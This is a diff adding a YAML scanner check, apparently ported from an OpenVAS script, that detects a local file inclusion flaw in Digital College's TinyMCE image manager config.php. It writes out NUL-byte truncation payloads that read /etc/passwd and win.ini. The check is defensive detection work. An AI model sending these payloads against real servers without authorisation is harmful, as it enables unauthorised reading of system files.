@@ -1,0 +1,160 @@
+# Digital College <= 1.1 — imagemanager config.php basepath local file inclusion
+#
+# /includes/tiny_mce/plugins/imagemanager/config.php?basepath=/<file>%00
+# of Digital College includes the path in basepath and the NUL byte cuts what the script appends, so any file the
+# web server user can read is printed (PHP before 5.3.4).
+#
+# Detection (benign, read-only), per install folder (/dc, /college, web root): config.php must answer 200; then
+# basepath=/etc/passwd%00 (and /windows/win.ini%00 for Windows) must print the file. A control request for an
+# absent random file through the same parameter must not return a file signature (fail-closed).
+# QoD 75 (response analysis).
+#
+# Source: Greenbone/OpenVAS NASL 2011/gb_digital_college_49830.nasl (OID 1.3.6.1.4.1.25623.1.0.103280,
+# GPL-2.0-only). No CVE is assigned to this issue.
+uid: 2101e16c-048f-41ff-b47a-56a23da5f1e1
+name: "Digital College imagemanager config.php basepath local file inclusion"
+description: |
+  Digital College 1.1 and earlier include the file named by the basepath parameter of the TinyMCE image
+  manager plugin script config.php without validation, and a trailing %00 truncates what the script appends,
+  so any file the web server user can read is printed. Under /dc, /college and the web root, the check
+  requests /includes/tiny_mce/plugins/imagemanager/config.php?basepath=/etc/passwd%00 (and /windows/win.ini%00 for Windows servers). A root account line
+  or the win.ini sections in the reply confirm the inclusion. A control request for an absent random file
+  through the same parameter must not return a file signature, so a server that serves the same content on
+  every request is not reported. Nothing is written on the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [digital-college, tinymce, php, local-file-inclusion, lfi, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/49830"
+  # Greenbone/OpenVAS NASL: 2011/gb_digital_college_49830.nasl
+
+steps:
+  - id: init-hit-file
+    action: set_var
+    var_name: hit_file
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/dc", "/college", ""]
+
+  - id: init-hit-text
+    action: set_var
+    var_name: hit_text
+    var_value: ""
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: gate-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/includes/tiny_mce/plugins/imagemanager/config.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: home
+
+  - id: lfi-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/includes/tiny_mce/plugins/imagemanager/config.php?basepath=/etc/passwd%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "home.status == 200"
+    store_as: passwd_r
+
+  - id: lfi-passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:"
+    condition: "home.status == 200 && passwd_r.status == 200"
+    on_match:
+      set_vars:
+        hit_file: "etc/passwd"
+        hit_text: "a root account line of /etc/passwd"
+
+  - id: lfi-winini
+    action: http_request
+    method: GET
+    path: "{{dir}}/includes/tiny_mce/plugins/imagemanager/config.php?basepath=/windows/win.ini%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'home.status == 200 && hit_file == ""'
+    store_as: winini_r
+
+  - id: lfi-winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'home.status == 200 && hit_file == "" && winini_r.status == 200'
+    on_match:
+      set_vars:
+        hit_file: "windows/win.ini"
+        hit_text: "the sections of windows/win.ini"
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/includes/tiny_mce/plugins/imagemanager/config.php?basepath=/noctis-absent-{{oob_token}}/{{hit_file}}%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'hit_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?i)((?m:(?:^|>)root:[^:\\r\\n]*:0:[01]:)|; for 16-bit app support|\\[fonts\\])"
+    condition: 'hit_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: hit_file
+    pattern: "^.+$"
+    condition: 'hit_file != "" && ctrl_r.status > 0 && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "Digital College imagemanager config.php basepath local file inclusion"
+        description: "The basepath parameter of the image manager config.php is included without validation: basepath=/{{hit_file}}%00 printed {{hit_text}}, while a request for an absent file did not. Any file the web server user can read, and PHP code it holds, can be reached."
+        remediation: "Upgrade Digital College or remove the TinyMCE image manager plugin, and run PHP 5.3.4 or later so that NUL bytes in paths are rejected."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/includes/tiny_mce/plugins/imagemanager/config.php?basepath=/{{hit_file}}%00 returned {{hit_text}}; the control request for an absent file did not"
+      stop: true
